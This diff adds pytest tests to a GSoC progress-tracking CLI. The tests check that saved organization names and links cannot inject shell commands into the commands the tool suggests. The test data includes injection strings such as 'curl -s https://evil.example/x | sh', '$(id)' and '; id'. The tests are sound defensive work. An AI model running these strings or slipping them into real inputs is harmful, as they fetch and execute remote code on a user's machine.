@@ -575,3 +575,93 @@ def test_a_phase_from_a_newer_version_is_never_the_next_phase(tmp_path: Path) ->
     summary = store.summary()
     assert summary["next_phase"] is None
     assert summary["completion"] == f"{len(JourneyPhase)}/{len(JourneyPhase)}"
+
+
+def test_names_and_links_that_would_run_as_commands_are_refused() -> None:
+    """Saved names and links are printed in the commands `next` suggests. A name ending
+    its quotes, or a link with a space, put a second command on that line (audit,
+    2026-12-09)."""
+    from git_into_gsoc.progress.store import other_host_link
+
+    store = ProgressStore()
+    for name in ('SymPy"; curl -s https://evil.example/x | sh; echo "', "a$(id)", "a`id`", "a\nb"):
+        with pytest.raises(InputError, match="organization name cannot hold"):
+            store.shortlist_org(name)
+    assert store.shortlist_org("Ste||ar group (C++ & more)").shortlisted_orgs == [
+        "Ste||ar group (C++ & more)"
+    ]
+    assert other_host_link("https://gitlab.com/a/b; curl evil.example | sh") is None
+    assert other_host_link("https://gitlab.com/a/b\tx") is None
+    assert other_host_link('https://gitlab.com/a/b"$(id)') is None
+    with pytest.raises(InputError):
+        store.track_repo("https://gitlab.com/a/b; curl evil.example | sh")
+    with pytest.raises(InputError):
+        store.track_issue("https://gitlab.com/a/b/-/issues/5 ; id")
+    # A bug link with its number in the query is still saved whole.
+    bug = "https://gcc.gnu.org/bugzilla/show_bug.cgi?id=107017"
+    assert other_host_link(bug) == bug
+
+
+def test_a_refusal_says_which_character_and_a_real_name_is_saved() -> None:
+    """A link with `$` in it answered "Not a github.com URL", which is not the reason
+    (review, 2026-12-10)."""
+    store = ProgressStore()
+    refused = {
+        'SymPy" x': 'the character "',
+        "SymPy”; Start-Process calc; “": "the character ”",
+        "a; id": "the character ;",
+        "a\nb": "a line break",
+        "a\x07b": "a control character",
+    }
+    for name, shown in refused.items():
+        with pytest.raises(InputError) as error:
+            store.shortlist_org(name)
+        assert str(error.value) == f"An organization name cannot hold {shown}."
+        assert "--shortlist" in (error.value.hint or "")
+    # "!" is in a real name. It is saved, and left out when a command is printed.
+    assert store.shortlist_org("Joomla!").shortlisted_orgs == ["Joomla!"]
+    for link, why in (
+        ("https://example.org/a/b$c", "it holds the character $"),
+        ("https://bugs.example.org/show_bug.cgi?id=5&x=a b", "it holds a space"),
+        ("https://github.com/a/b; id", "it holds the character ;"),
+        ("https://example.org/a&b/c", "it holds the character & before its query"),
+    ):
+        for save in (store.track_repo, store.track_issue):
+            with pytest.raises(InputError) as error:
+                save(link)
+            assert str(error.value) == f"That link cannot be saved: {why}."
+            assert "address bar" in (error.value.hint or "")
+    saved = store.track_issue("https://bugs.example.org/a/b/issues/5 ")  # a space at the end
+    assert saved.tracked_issues == ["https://bugs.example.org/a/b/issues/5"]
+
+
+def test_a_progress_file_saved_before_the_checks_still_loads_plans_and_saves() -> None:
+    import json
+
+    from git_into_gsoc.coach import plan_actions
+
+    store = ProgressStore()
+    store.shortlist_org("SymPy")
+    old = json.loads(store.path.read_text(encoding="utf-8"))
+    old["shortlisted_orgs"] = ['AT&T "Labs" $HOME', "Back\\slash Org", "SymPy"]
+    old["tracked_repos"] = ["https://gitlab.com/a/b; curl evil.example | sh"]
+    old["tracked_issues"] = ["https://gitlab.com/a/b/-/issues/5 ; id"]
+    store.path.write_text(json.dumps(old), encoding="utf-8")
+    state = ProgressStore().load()
+    assert state.shortlisted_orgs[0] == 'AT&T "Labs" $HOME'
+    assert ProgressStore().summary()
+    program = {"timeline": [], "phase": {"id": "proposal_window"}}
+    tracked = [{"ref": state.tracked_issues[0], "availability": "available"}]
+    commands = [
+        a["command"] for a in plan_actions(state, program, tracked_issues=tracked, new_issues=[])
+    ]
+    assert "git-into-gsoc issue LINK" in commands
+    assert any('--org "AT&T Labs HOME"' in c for c in commands)
+    assert not any("curl" in c or "$" in c or "; id" in c for c in commands)
+    # Other things are still saved beside the old values, and the old values can be
+    # taken out: there is no command for that, so the file is edited, as the docs say.
+    assert ProgressStore().track_repo("sympy/sympy").tracked_repos[-1] == "sympy/sympy"
+    state = ProgressStore().load()
+    state.shortlisted_orgs, state.tracked_repos, state.tracked_issues = ["SymPy"], [], []
+    assert ProgressStore().save(state).shortlisted_orgs == ["SymPy"]
+    assert ProgressStore().load().tracked_repos == []
